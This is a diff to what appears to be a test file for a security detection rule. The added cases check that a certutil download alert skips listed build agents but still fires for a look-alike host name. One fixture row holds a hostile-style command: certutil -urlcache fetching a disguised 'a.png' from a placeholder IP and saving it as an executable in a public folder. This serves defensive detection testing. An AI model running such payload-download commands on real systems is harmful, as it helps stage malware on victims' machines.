@@ -32,3 +32,19 @@ cases:
         - {Timestamp: -15m, ReportId: 2005, DeviceId: 5a0c8e3b77, FileName: certutil.exe, ProcessCommandLine: certutil -verify C:\certs\root.cer}
         - {Timestamp: -15m, ReportId: 2006, DeviceId: 5a0c8e3b77, FileName: regsvr32.exe, ProcessCommandLine: regsvr32 /s C:\Program Files\Vendor\plugin.dll}
         - {Timestamp: -15m, ReportId: 2007, DeviceId: 5a0c8e3b77, FileName: mshta.exe, ProcessCommandLine: mshta.exe C:\Program Files\Vendor\setup.hta}
+  - name: A build agent's revocation list fetch is left out by its exclusion
+    description: >-
+      exclusions/build-agents.yaml leaves the build agents out of this rule, matching the host's
+      name in any case.
+    expect: no_alert
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -30m, ReportId: 2008, DeviceId: 7c41d09e21, DeviceName: build-agent-01.contoso.com, FileName: certutil.exe, ProcessCommandLine: certutil -urlcache -f http://pki.contoso.com/crl/root.crl C:\agent\_work\root.crl}
+        - {Timestamp: -30m, ReportId: 2009, DeviceId: 7c41d09e22, DeviceName: BUILD-AGENT-02.CONTOSO.COM, FileName: certutil.exe, ProcessCommandLine: certutil -urlcache -f http://pki.contoso.com/crl/root.crl C:\agent\_work\root.crl}
+  - name: A host named only like a build agent is not left out
+    description: The exclusion matches whole names, so a host whose name starts the same still alerts.
+    expect: alert
+    count: 1
+    rows:
+      DeviceProcessEvents:
+        - {Timestamp: -30m, ReportId: 2010, DeviceId: 7c41d09e23, DeviceName: build-agent-01-dev.contoso.com, FileName: certutil.exe, ProcessCommandLine: certutil -urlcache -f http://203.0.113.7/a.png C:\Users\Public\a.exe}
